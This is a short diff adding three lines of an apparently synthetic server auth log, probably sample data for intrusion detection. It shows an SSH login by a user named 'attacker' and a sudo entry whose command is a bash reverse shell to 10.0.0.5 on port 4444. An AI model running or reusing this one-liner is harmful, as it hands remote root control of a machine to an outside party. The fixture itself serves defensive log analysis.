@@ -1,0 +1,3 @@
+May 15 10:00:01 server sshd[1400]: Accepted password for attacker from 192.168.1.200 port 22 ssh2
+May 15 10:00:05 server sudo: attacker : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -i >& /dev/tcp/10.0.0.5/4444 0>&1
+May 15 10:00:10 server sshd[1405]: Accepted password for attacker from 192.168.1.200 port 22 ssh2
